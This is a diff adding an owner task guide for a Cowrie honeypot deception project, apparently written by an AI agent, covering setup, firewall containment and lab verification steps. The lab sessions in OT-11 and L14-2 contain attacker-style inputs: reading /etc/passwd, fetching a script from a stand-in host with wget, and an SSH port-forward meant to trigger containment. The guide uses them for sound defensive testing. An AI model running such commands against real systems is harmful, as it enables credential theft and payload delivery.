@@ -1,0 +1,469 @@
+# Owner task guides
+
+**Purpose (D-231):** every task that needs the project owner gets a complete guide covering:
+1. why the task is needed;
+2. what to do;
+3. where to do it;
+4. the exact commands or actions;
+5. the expected output;
+6. how to check that it worked;
+7. what to send back.
+
+Claude finishes every independent step first and continues with whatever depends on a task as soon as you report it done.
+
+**Rules for every task:**
+- Never paste a secret, token or password into the chat. Checks below print only "set"/"missing", lengths and hashes.
+- Never change the VM's NAT adapter (`ens33`), its default route or the VM-to-host link.
+- Run commands on the Ubuntu VM from the repository root, `~/projects/Main-Repo`, unless the guide says Kali or Windows.
+- If any output differs from "Expected", stop and send the output as it is. Don't try to fix it.
+
+**Status legend:**
+- **NOW**: can be done today.
+- **LATER (after X)**: the guide is complete, but the task becomes due when phase X lands. Claude will tell you, and will repeat the guide in chat.
+
+| ID | Task | Status |
+|---|---|---|
+| OT-01 | Review, approve the commit of, and push the reconstruction (and later commits) | NOW |
+| OT-02 | Approve a download of `cowrie==3.1.5` for local trial tests (only if asked) | Only if Claude asks |
+| OT-03 | Complete `.env` (missing tokens and modes) | NOW |
+| OT-04 | Install the Cowrie egress drop | NOW |
+| OT-05 | Install the firewall executor | NOW |
+| OT-06 | Inventory the running containers and Docker networks | NOW |
+| OT-07 | Back up the platform database | NOW (again before OT-11) |
+| OT-08 | Rebuild the Cowrie image with extension v3 and restart Cowrie | LATER (after Phase 13 v2 code) |
+| OT-09 | Lab verification of every deception action (VM and Kali) | LATER (after OT-08) |
+| OT-10 | Phase 14 live verification (L14-1 to L14-8) | LATER (after OT-08; OT-03 to OT-05 done) |
+| OT-11 | Start the application stack and step through shadow → act-frozen → act-learn (L15) | LATER (after Phase 15 v2) |
+| OT-12 | Decide where persona campaigns run, then run or authorize them | Decision NOW; runs LATER (Phase 13C) |
+| OT-13 | Optional human attacker sessions from Kali | LATER (Phase 13C) |
+| OT-14 | Approve the persona library and the Phase 13C acceptance plan | LATER (after T0/T1) |
+| OT-15 | Decide how brute force is treated by the connection-flood trigger (R-13) | NOW |
+| OT-16 | Decide whether personas may use TRAIN-split command sequences | NOW |
+| OT-17 | Open the updated playbook in Word and check its layout | NOW |
+
+---
+
+## OT-01 — Review, commit and push the reconstruction
+
+1. **Why:** the reconstruction changes many documents. Nothing is committed until you say so, and the VM has no GitHub credentials, so only you can push.
+2. **What:** review the change list, tell Claude to commit, then push the branch.
+3. **Where:** Ubuntu VM terminal, repository root.
+4. **Commands:**
+   - Review the change list:
+     ```bash
+     cd ~/projects/Main-Repo
+     git status --short
+     git diff --stat
+     ```
+     The full list with reasons is `docs/RECONSTRUCTION_PLAN.md` §9.
+   - Tell Claude in chat: **"Commit the reconstruction"**. Claude commits on branch `rl-adaptive-reconstruction`.
+   - Push. Git asks for a username and password: the username is `honeynetproject`; the password is a GitHub *personal access token* with "Contents: read and write" on `honeynetproject/Main-Repo`. Create one at github.com → Settings → Developer settings → Fine-grained tokens. Don't store the token in the repository.
+     ```bash
+     git push -u origin rl-adaptive-reconstruction
+     ```
+5. **Expected:** `git push` ends with `* [new branch] rl-adaptive-reconstruction -> rl-adaptive-reconstruction`. This branch contains all earlier unpushed work too: the audit remediation, 13A and 13B.
+6. **Verify:**
+   ```bash
+   git rev-parse HEAD
+   git ls-remote origin refs/heads/rl-adaptive-reconstruction
+   ```
+   Both lines must show the same hash.
+7. **Send back:** the two hashes, or the error text.
+
+## OT-02 — Approve a Cowrie 3.1.5 download for local trial tests (only if Claude asks)
+
+1. **Why:** the extension's `twisted.trial` tests need the real Cowrie 3.1.5 classes. A copy from 2026-11-19 sits on the VM's temporary filesystem; if it is gone, it has to be downloaded from PyPI again. Downloads need your approval.
+2. **What:** say yes or no. Claude runs the commands.
+3. **Where:** chat.
+4. **Commands Claude would run** (in a session scratch directory, never in the repository):
+   ```bash
+   python3 -m venv <scratch>/venv-cowrie && <scratch>/venv-cowrie/bin/pip install cowrie==3.1.5
+   ```
+   This downloads Cowrie 3.1.5 and its dependencies, Twisted included (tens of MB), from pypi.org.
+5. **Expected:** Claude reports that the installed `getCommand` source hash matches the pin `65b935ba…`.
+6. **Verify:** Claude shows the hash comparison and the trial results.
+7. **Send back:** "OT-02 approved" or "OT-02 not approved". If you decline, the trial tests run only in your image build (OT-08).
+
+## OT-03 — Complete `.env`
+
+1. **Why:** the services refuse to work without their API tokens (D-191), the Safety Guard needs its own token for the disconnect route, and modes must be explicit. Your `.env` currently has only the Cowrie control token.
+2. **What:** add the missing keys with fresh random values and keep the file private.
+3. **Where:** Ubuntu VM, repository root.
+4. **Commands:**
+   ```bash
+   cd ~/projects/Main-Repo
+   cp -p .env .env.bak-$(date +%Y%m%d)
+   for k in AI_CORE_API_TOKEN CONTROLLER_API_TOKEN GUARD_API_TOKEN CDP_GUARD_TOKEN; do
+     if ! grep -q "^$k=." .env; then sed -i "/^$k=/d" .env; echo "$k=$(python3 -c 'import secrets; print(secrets.token_urlsafe(32))')" >> .env; fi
+   done
+   grep -q '^ORCHESTRATOR_MODE=' .env || echo 'ORCHESTRATOR_MODE=shadow' >> .env
+   grep -q '^GUARD_MODE=' .env || echo 'GUARD_MODE=detect' >> .env
+   chmod 600 .env
+   ```
+5. **Expected:** no output.
+6. **Verify** (prints no secret):
+   ```bash
+   python3 - <<'EOF'
+   import os
+   kv = dict(l.split('=', 1) for l in open('.env').read().splitlines() if '=' in l and not l.startswith('#'))
+   keys = ['CDP_CONTROL_TOKEN', 'CDP_GUARD_TOKEN', 'AI_CORE_API_TOKEN', 'CONTROLLER_API_TOKEN', 'GUARD_API_TOKEN']
+   for k in keys:
+       v = kv.get(k, '')
+       print(k, 'set' if len(v) >= 32 else 'MISSING-OR-SHORT', len(v))
+   print('all distinct:', len({kv.get(k) for k in keys}) == len(keys))
+   print('ORCHESTRATOR_MODE =', kv.get('ORCHESTRATOR_MODE'), '| GUARD_MODE =', kv.get('GUARD_MODE'))
+   print('file mode:', oct(os.stat('.env').st_mode & 0o777))
+   EOF
+   ```
+   Expected: five lines ending in `set 43` (or another length of at least 32); `all distinct: True`; `shadow` and `detect`; `file mode: 0o600`.
+7. **Send back:** the verification output.
+
+## OT-04 — Install the Cowrie egress drop
+
+1. **Why:** defence in depth for the rule that no deception profile opens an outbound connection (D-218, D-177). It also gives the lab a counter to show that nothing left.
+2. **What:** install the systemd unit that adds one DOCKER-USER rule for Cowrie's address 172.28.0.10.
+3. **Where:** Ubuntu VM, repository root. It needs `sudo`.
+4. **Commands:**
+   ```bash
+   sudo install -m 0755 deploy/egress/cdp-cowrie-egress.sh /usr/local/sbin/cdp-cowrie-egress
+   sudo install -m 0644 deploy/egress/cdp-cowrie-egress.service /etc/systemd/system/
+   sudo systemctl daemon-reload && sudo systemctl enable --now cdp-cowrie-egress.service
+   sudo deploy/egress/cdp-cowrie-egress.sh verify
+   ```
+5. **Expected:** the last command prints `…: PASS - outbound connection from Cowrie refused or dropped`.
+6. **Verify:**
+   ```bash
+   systemctl is-active cdp-cowrie-egress.service
+   sudo iptables -L DOCKER-USER -v -n | grep 172.28.0.10
+   ```
+   Expected: `active`, and one DROP rule for source 172.28.0.10.
+7. **Send back:** the output of all three commands.
+
+## OT-05 — Install the firewall executor
+
+1. **Why:** the independent Safety Guard needs it to block an attacker's address at Cowrie's SSH port (Phase 14). The agent never uses it.
+2. **What:** run the installer, put the printed group id into `.env`, and check health.
+3. **Where:** Ubuntu VM, repository root. It needs `sudo`; the installer installs `ipset` with apt if it is missing, which needs the NAT link to be up.
+4. **Commands:**
+   ```bash
+   sudo deploy/firewall-executor/install.sh
+   ```
+   Copy the printed number into `.env`, replacing `<gid>`:
+   ```bash
+   sed -i '/^FIREWALL_EXECUTOR_GID=/d' .env && echo 'FIREWALL_EXECUTOR_GID=<gid>' >> .env
+   printf '{"op":"health"}\n' | sudo nc -U /run/cdp-firewall/executor.sock
+   ```
+5. **Expected:** the installer prints `FIREWALL_EXECUTOR_GID=<number>`. The health call prints a JSON line starting `{"ok": true, "rule_present": true`.
+6. **Verify:**
+   ```bash
+   systemctl is-active cdp-firewall-executor.service
+   sudo ipset list cdp_blocked | head -8
+   grep -c '^FIREWALL_EXECUTOR_GID=[0-9]' .env
+   ```
+   Expected: `active`; a set named `cdp_blocked` with no members; `1`.
+7. **Send back:** the installer output, the health line and the verification output.
+
+## OT-06 — Inventory containers and networks
+
+1. **Why:** the 2026-11-20 audit found a non-Cowrie container attached to `control_plane` and an undeclared `172.19.0.0/16` bridge (A-02). It must be identified before any compose change.
+2. **What:** list them. This is read-only.
+3. **Where:** Ubuntu VM. It needs `sudo`.
+4. **Commands:**
+   ```bash
+   sudo docker ps -a --format 'table {{.Names}}\t{{.Image}}\t{{.Status}}\t{{.Networks}}'
+   sudo docker network ls
+   for n in $(sudo docker network ls -q); do sudo docker network inspect -f '{{.Name}} {{range .IPAM.Config}}{{.Subnet}}{{end}} {{range $k,$v := .Containers}}{{$v.Name}}={{$v.IPv4Address}} {{end}}' $n; done
+   ```
+5. **Expected:** a table that includes the `cowrie` container, and the network list.
+6. **Verify:** nothing to check; Claude analyses the output.
+7. **Send back:** all output.
+
+## OT-07 — Back up the platform database
+
+1. **Why:** the new ai-core migrates the schema (additive). A backup makes that reversible.
+2. **What:** copy the database file and confirm the copy is identical.
+3. **Where:** Ubuntu VM, repository root.
+4. **Commands:**
+   ```bash
+   ls -l data/app/db/
+   sudo cp -p data/app/db/platform.sqlite3 data/app/db/platform.sqlite3.bak-$(date +%Y%m%d)
+   sudo sha256sum data/app/db/platform.sqlite3 data/app/db/platform.sqlite3.bak-*
+   ```
+5. **Expected:** two identical hashes.
+6. **Verify:** compare the two hashes.
+7. **Send back:** the `ls -l` and `sha256sum` output.
+
+## OT-08 — Rebuild the Cowrie image with extension v3 and restart Cowrie (LATER)
+
+1. **Why:** the deception actions live in the Cowrie extension; the running Cowrie still has extension v1. The build also runs the extension's trial tests against the real Cowrie classes.
+2. **What:** build from a clean, committed tree, restart Cowrie, and check the extension's health.
+3. **Where:** Ubuntu VM, repository root. It needs `sudo`. Claude will say when the Phase 13 v2 code is committed.
+4. **Commands:**
+   ```bash
+   git status --short          # must print nothing
+   sudo -E deploy/build.sh     # add --ml for the DistilBERT ai-core image
+   sudo docker compose up -d cowrie
+   sudo docker compose ps cowrie
+   sudo docker compose exec cowrie /cowrie/cowrie-env/bin/python3 -c "import urllib.request,os,json; h=json.load(urllib.request.urlopen(urllib.request.Request('http://172.28.0.10:2224/internal/v1/health', headers={'Authorization':'Bearer '+os.environ['COWRIE_OUTPUT_CDPCONTROL_TOKEN']}))); print({k:h.get(k) for k in ('extension_version','extension_commit','hook_ok','supported_profiles')})"
+   ```
+5. **Expected:**
+   - the build log ends with `build log kept in reports/build/build-….log`, and the trial section reports `PASSED`;
+   - `docker compose ps` shows `cowrie` as `running (healthy)`;
+   - the health line shows `extension_version: cdp-cowrie-ext-v3`, a 12-character `extension_commit`, `hook_ok: True` and all eight profiles in `supported_profiles`.
+6. **Verify:**
+   ```bash
+   grep -E "PASSED|FAILED" reports/build/build-*.log | tail -3
+   ```
+   It must show no FAILED line.
+7. **Send back:** that grep output, the `ps` line and the health line.
+
+## OT-09 — Lab verification of every deception action (LATER, after OT-08)
+
+1. **Why:** an action may be used by the agent only after its effect is verified on the real honeypot (D-217, T09-v2).
+2. **What:** run the scripted checks from the VM and from Kali, and capture the egress counters before and after.
+3. **Where:** Ubuntu VM (repository root) and the Kali VM. Script: `scripts/phase13v2/deception_lab_test.py`, delivered with Phase 13 v2; Claude confirms when it exists.
+4. **Commands:**
+   - On the VM, capture the egress counters before:
+     ```bash
+     mkdir -p reports/phase13v2
+     sudo iptables -L DOCKER-USER -v -n -x | grep 172.28.0.10 > reports/phase13v2/egress_before.txt
+     ```
+   - On the VM, run the checks:
+     ```bash
+     .venv/bin/python scripts/phase13v2/deception_lab_test.py vm-actions
+     .venv/bin/python scripts/phase13v2/deception_lab_test.py isolation
+     ```
+   - On the VM, copy the script to Kali (replace `<kali-user>`):
+     ```bash
+     scp scripts/phase13v2/deception_lab_test.py <kali-user>@10.77.10.20:~/
+     ```
+   - On Kali (it asks for the honeypot test credentials from `data/cowrie/etc/userdb.txt`):
+     ```bash
+     python3 ~/deception_lab_test.py kali --out ~/phase13v2_kali.json
+     ```
+   - On the VM, fetch the Kali result, import it and capture the egress counters after:
+     ```bash
+     scp <kali-user>@10.77.10.20:~/phase13v2_kali.json reports/phase13v2/
+     .venv/bin/python scripts/phase13v2/deception_lab_test.py import-kali reports/phase13v2/phase13v2_kali.json
+     sudo iptables -L DOCKER-USER -v -n -x | grep 172.28.0.10 > reports/phase13v2/egress_after.txt
+     .venv/bin/python scripts/phase13v2/deception_lab_test.py egress reports/phase13v2/egress_before.txt reports/phase13v2/egress_after.txt
+     ```
+5. **Expected:**
+   - each subcommand ends with a summary line `PASS n / n`, and per profile `PASS`;
+   - `egress` prints `PASS - 0 outbound packets from Cowrie`.
+6. **Verify:** `docs/phases/evidence/phase13v2_lab.json` exists and lists every profile with `"pass": true`.
+7. **Send back:** the summary lines of each command. The JSON is in the repository, so Claude reads it directly.
+
+## OT-10 — Phase 14 live verification, L14-1 to L14-8 (LATER, after OT-08; OT-03 to OT-05 done)
+
+1. **Why:** containment must be proven live and independent of the agent before Kali-originated learning runs (D-225; Phase 14 AC14-3 to AC14-9).
+2. **What:** run the eight checks below and record the outputs.
+3. **Where:** Ubuntu VM (repository root) and Kali. Have the honeypot test username ready. Claude adds a helper, `scripts/phase14/lab_checks.py`, for the parts that need API calls, and will confirm when it exists. The commands that need nothing new are given here.
+4. **Commands:**
+   - **Start the stack in detect mode:**
+     ```bash
+     sudo docker compose --profile application up -d
+     sudo docker compose --profile application ps
+     ```
+   - **L14-1, executor negative cases** (VM):
+     ```bash
+     for ip in 10.77.20.20 192.168.23.1 8.8.8.8 not-an-ip; do printf '{"op":"block_source_ip","ip":"%s","request_id":"l14-1","session_id":"l14"}\n' "$ip" | sudo nc -U /run/cdp-firewall/executor.sock; echo; done
+     ```
+   - **L14-2, detect mode** (Kali). Enter the password, wait 15 s, then press Ctrl+C:
+     ```bash
+     ssh -p 2222 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -N -L 9999:198.51.100.1:80 <user>@10.77.10.10
+     ```
+     Then on the VM:
+     ```bash
+     sudo docker compose exec -T ai-core python3 -c "import os,json,urllib.request as u; r=u.urlopen(u.Request('http://127.0.0.1:8000/api/v1/containments', headers={'Authorization':'Bearer '+os.environ['AI_CORE_API_TOKEN']})); print(json.dumps(json.load(r), indent=1)[:3000])"
+     ```
+   - **L14-3, enforce mode** (T10). On the VM:
+     ```bash
+     sed -i 's/^GUARD_MODE=.*/GUARD_MODE=enforce/' .env && sudo docker compose --profile application up -d safety-guard
+     ```
+     Repeat the Kali port-forward command from L14-2. Then on the VM:
+     ```bash
+     sudo ipset list cdp_blocked
+     sudo iptables -L DOCKER-USER -v -n -x | head -20
+     ```
+     Then on Kali this must time out:
+     ```bash
+     ssh -p 2222 -o ConnectTimeout=5 <user>@10.77.10.10
+     ```
+   - **L14-4, failure reported as failure** (T11). Unblock first (see L14-6), then on the VM:
+     ```bash
+     sudo systemctl stop cdp-firewall-executor.service
+     ```
+     Repeat the Kali port-forward, read `/api/v1/containments` as in L14-2, then:
+     ```bash
+     sudo systemctl start cdp-firewall-executor.service
+     ```
+   - **L14-5, historical catch-up** (VM):
+     ```bash
+     sudo docker compose --profile application restart safety-guard
+     ```
+     Then read `/api/v1/containments` again. Old hits must show mode `historical`, and nothing new may be blocked.
+   - **L14-6, unblock** (VM):
+     ```bash
+     printf '{"op":"unblock_source_ip","ip":"10.77.10.20","request_id":"l14-6"}\n' | sudo nc -U /run/cdp-firewall/executor.sock
+     ```
+     Then Kali must be able to connect again with `ssh -p 2222 <user>@10.77.10.10`.
+   - **L14-7, reboot with an active block** (VM). Block once more (repeat L14-3), then run `sudo reboot`. After the reboot, from the repository root:
+     ```bash
+     sudo deploy/reboot_check.sh
+     ```
+   - **L14-8, boundary from Kali:**
+     ```bash
+     for p in 2222 2224 8000 9000 9100 8501; do nc -z -w3 10.77.10.10 $p && echo "$p OPEN" || echo "$p closed"; done
+     ```
+   - **Return to detect mode** (VM):
+     ```bash
+     sed -i 's/^GUARD_MODE=.*/GUARD_MODE=detect/' .env && sudo docker compose --profile application up -d safety-guard
+     ```
+5. **Expected:**
+   - L14-1: every reply has `"ok": false` with a code.
+   - L14-2: a containment record with `skipped` statuses; nothing in `cdp_blocked`.
+   - L14-3: `block_status` `verified`; 10.77.10.20 is in `cdp_blocked`; the DOCKER-USER counter is above 0; the Kali reconnect times out.
+   - L14-4: `block_status` `failed`, `verified` 0.
+   - L14-5: `historical` entries only.
+   - L14-6: the IP is removed and Kali connects.
+   - L14-7: `reboot_check.sh` prints PASS lines, and the block is restored or marked missing.
+   - L14-8: only `2222 OPEN`.
+6. **Verify:** Claude checks every output against Phase 14 spec §6.
+7. **Send back:** every command's output, labelled L14-1 to L14-8.
+
+## OT-11 — Start the stack and step through the agent modes (LATER, after Phase 15 v2)
+
+1. **Why:** this proves that the learning agent is the live decision-maker and that its modes behave as specified (Phase 15 v2 L15-1 to L15-8).
+2. **What:** run the agent in `shadow`, then `act-frozen`, then `act-learn`, with a Kali session in each.
+3. **Where:** Ubuntu VM (repository root) and Kali. The helper `scripts/phase15v2/lab_checks.py` is delivered with Phase 15 v2; Claude confirms when it exists.
+4. **Commands:**
+   - Back up first (OT-07), then build and start:
+     ```bash
+     sudo -E deploy/build.sh
+     sudo docker compose --profile application up -d
+     .venv/bin/python scripts/phase15v2/lab_checks.py health
+     ```
+   - **Shadow:** confirm `ORCHESTRATOR_MODE=shadow` in `.env`. Run a Kali session:
+     ```bash
+     ssh -p 2222 <user>@10.77.10.10
+     ```
+     Type `uname -a`, `cat /etc/passwd`, `wget http://example.invalid/x.sh`, `ls -la /root`, `exit`. Then on the VM:
+     ```bash
+     .venv/bin/python scripts/phase15v2/lab_checks.py shadow --last-session
+     ```
+   - **Act-frozen:** set the mode and restart ai-core, then repeat the Kali session and check:
+     ```bash
+     sed -i 's/^ORCHESTRATOR_MODE=.*/ORCHESTRATOR_MODE=act-frozen/' .env && sudo docker compose --profile application up -d ai-core
+     .venv/bin/python scripts/phase15v2/lab_checks.py act --last-session
+     ```
+   - **Act-learn:** set the mode and restart ai-core, repeat the session, then restart ai-core to test persistence:
+     ```bash
+     sed -i 's/^ORCHESTRATOR_MODE=.*/ORCHESTRATOR_MODE=act-learn/' .env && sudo docker compose --profile application up -d ai-core
+     .venv/bin/python scripts/phase15v2/lab_checks.py learn --last-session
+     sudo docker compose --profile application restart ai-core
+     .venv/bin/python scripts/phase15v2/lab_checks.py learn --resume-check
+     ```
+   - **Controller down:**
+     ```bash
+     sudo docker compose --profile application stop controller
+     ```
+     Run a short Kali session, then:
+     ```bash
+     .venv/bin/python scripts/phase15v2/lab_checks.py controller-down --last-session
+     sudo docker compose --profile application start controller
+     ```
+5. **Expected:**
+   - shadow: decisions recorded, none submitted, no Q-table change;
+   - act-frozen: decisions submitted, `applied` only after read-back, and the session's output changed as its profile specifies;
+   - act-learn: transitions with reward components, the Q-table checksum changes, and the restart resumes from the same checksum;
+   - controller down: decisions recorded as `failed / controller_unreachable`, and ingestion continues.
+
+   Each helper call ends with `PASS` or `FAIL` and a reason.
+6. **Verify:** `docs/phases/evidence/phase15v2_lab.json` lists every L15 check.
+7. **Send back:** each helper's final lines.
+
+## OT-12 — Persona campaigns: where they run (decision NOW), running them (LATER)
+
+1. **Why:** the agent learns from many live sessions, so a persona runner drives real SSH sessions against Cowrie.
+   - **From the VM host:** the source address is 10.77.10.10, which the guard's executor refuses to block, so runs are never cut short. Containment paths are not exercised.
+   - **From Kali:** the source is 10.77.10.20, which is realistic. Pacing must stay below the guard's triggers (see OT-15).
+2. **What now:** choose (a) the VM host, run by Claude after your go-ahead each time; (b) the VM host, run by you; or (c) Kali, run by you. Claude recommends (a) for training volume, plus (c) for the frozen-probe and containment checks.
+3. **Where:** chat (the decision); later the VM or Kali.
+4. **Commands (LATER, with the runner delivered in Phase 13C; Claude confirms the exact flags then):**
+   ```bash
+   .venv/bin/python scripts/phase13c/persona_runner.py run --set train --sessions 150 --concurrency 4 --out reports/phase13c/run-$(date -u +%Y%m%dT%H%M%SZ)
+   ```
+5. **Expected:** a summary line `sessions ok n/n, mapped n/n`.
+6. **Verify:** the run directory contains `summary.json` with `"guard_triggers": 0`, unless containment was the point of the run.
+7. **Send back now:** "OT-12: (a)", "(b)" or "(c)", and whether Claude may start runs without asking each time (for example "per run" or "per campaign").
+
+## OT-13 — Optional human attacker sessions from Kali (LATER, Phase 13C)
+
+1. **Why:** this gives qualitative evidence of how a human reacts to the agent's deceptions. It is reported separately and is never statistical (D-226).
+2. **What:** 3–5 sessions of 15–20 minutes each, acting like an attacker who wants credentials, a foothold and persistence. Use no real malware, no real credentials and no attacks on anything but `10.77.10.10:2222`.
+3. **Where:** Kali, with the stack in `act-learn` (or `act-frozen`, if Claude asks).
+4. **Commands:**
+   ```bash
+   date -u
+   ssh -p 2222 <user>@10.77.10.10
+   ```
+   Explore freely, then `exit`, then run `date -u` again.
+5. **Expected:** normal sessions. Some commands will answer differently as the agent switches profiles.
+6. **Verify:** none for you.
+7. **Send back:** the start and end times (UTC) of each session and a sentence or two on anything that felt off or convincing.
+
+## OT-14 — Approve the persona library and the Phase 13C acceptance plan (LATER)
+
+1. **Why:** live learning runs and their pass criteria must be fixed before results exist (Phase 13C §8).
+2. **What:** read `docs/phases/PHASE13C_ACCEPTANCE_PLAN.md` and the persona library summary Claude provides. Approve them or ask for changes.
+3. **Where:** chat and the repository.
+4. **Commands:**
+   ```bash
+   sha256sum docs/phases/PHASE13C_ACCEPTANCE_PLAN.md
+   ```
+5. **Expected:** the hash matches the one Claude quotes.
+6. **Verify:** compare the hashes.
+7. **Send back:** "Approve 13C acceptance plan <first 12 hex characters of the hash>", or your requested changes.
+
+## OT-15 — Brute-force treatment of the connection-flood trigger (decision NOW)
+
+1. **Why:** the trigger fires at 30 connections in 60 s from one source. That can contain brute-force attempts (contradicting D-185, finding R-13), and it limits how fast personas can connect from Kali.
+2. **What:** choose one option:
+   - (a) count only connections that authenticate (recommended: brute force never triggers, real floods of sessions still do);
+   - (b) raise the threshold (for example 120 in 60 s);
+   - (c) keep it as it is.
+3. **Where:** chat.
+4. **Commands:** none. Claude implements the choice in Phase 14 with a dated decision.
+5. **Expected:** none.
+6. **Verify:** Claude shows the decision entry and the tests.
+7. **Send back:** "OT-15: (a)", "(b) <number>" or "(c)".
+
+## OT-16 — May personas use TRAIN-split command sequences? (decision NOW)
+
+1. **Why:** personas built from real attacker command sequences are more realistic. The Phase 10 dataset's TRAIN split could seed them (D-149 needs your approval). TEST data is never used, under any answer.
+2. **What:** yes or no.
+3. **Where:** chat.
+4. **Commands:** none. If yes, raw sequences stay in git-ignored `private/` folders, and only derived, sanitized persona programs are committed.
+5. **Expected:** none.
+6. **Verify:** none.
+7. **Send back:** "OT-16: yes" or "OT-16: no (synthetic and lab-derived personas only)".
+
+## OT-17 — Check the playbook's layout in Word (NOW)
+
+1. **Why:** the playbook was edited in place to version 2.0 (D-230). No Word or LibreOffice is available on the VM, so its text and structure were checked, but its rendering was not.
+2. **What:** open the file and look through the changed sections.
+3. **Where:** Windows host. Copy `docs/Autonomous_Cyber_Deception_Full_Implementation_Playbook.docx` from the VM, with WinSCP or `scp` from PowerShell:
+   ```powershell
+   scp <vm-user>@192.168.23.130:~/projects/Main-Repo/docs/Autonomous_Cyber_Deception_Full_Implementation_Playbook.docx .
+   ```
+4. **Actions:** open it in Word, then check:
+   - the cover ("Version 2.0");
+   - "What changed in version 2.0" (a callout and an eight-row table);
+   - Part V (Phases 11 and 12);
+   - Part VI (Phases 13, 13C and 14);
+   - Phases 15–19;
+   - the appendices (conceptual loop code, API table, repository layout, acceptance matrix T01–T22, risks, Definition of Done).
+5. **Expected:** Word opens it without a repair prompt; tables have the dark header row; code blocks are grey; the numbered steps are aligned.
+6. **Verify:** no "unreadable content" message appears.
+7. **Send back:** "OT-17 OK", or a screenshot or description of anything broken.
